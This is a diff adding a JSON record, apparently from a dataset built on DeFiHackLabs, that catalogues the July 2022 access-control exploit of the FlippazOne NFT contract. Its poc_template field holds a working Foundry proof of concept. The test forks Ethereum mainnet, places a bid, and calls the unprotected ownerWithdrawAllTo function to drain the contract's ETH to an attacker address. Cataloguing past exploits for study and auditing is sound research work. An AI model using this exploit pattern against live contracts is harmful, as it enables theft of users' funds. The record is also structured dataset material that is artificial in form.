@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20220706_flippazone_nft",
+  "slug": "flippazonenft_accesscontrol",
+  "vuln_type": "Accesscontrol",
+  "protocol_name": "FlippazOne NFT",
+  "attack_date": "2022-07-06",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "FlippazOne NFT - Accesscontrol",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\n\npragma solidity >=0.7.0 <0.9.0;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ncontract ContractTest is Test {\n    CheatCodes cheat = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    Flippaz FlippazOne = Flippaz(0xE85A08Cf316F695eBE7c13736C8Cc38a7Cc3e944);\n\n    function setUp() public {\n        cheat.createSelectFork(\"mainnet\", 15_083_765); // fork mainnet at block 15083765\n    }\n\n    function testExploit() public {\n        address alice = cheat.addr(1);\n        emit log_named_uint(\"Before exploiting, ETH balance of FlippazOne Contract:\", address(FlippazOne).balance);\n        cheat.prank(msg.sender);\n        FlippazOne.bid{value: 2 ether}();\n        emit log_named_uint(\"After bidding, ETH balance of FlippazOne Contract:\", address(FlippazOne).balance);\n\n        //Attacker try to call ownerWithdrawAllTo() to drain all ETH from FlippazOne contract\n        FlippazOne.ownerWithdrawAllTo(address(alice));\n        emit log_named_uint(\"After exploiting, ETH balance of FlippazOne Contract:\", address(FlippazOne).balance);\n        emit log_named_uint(\"ETH balance of attacker Alice:\", address(alice).balance);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-07/FlippazOne_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false
+  }
+}
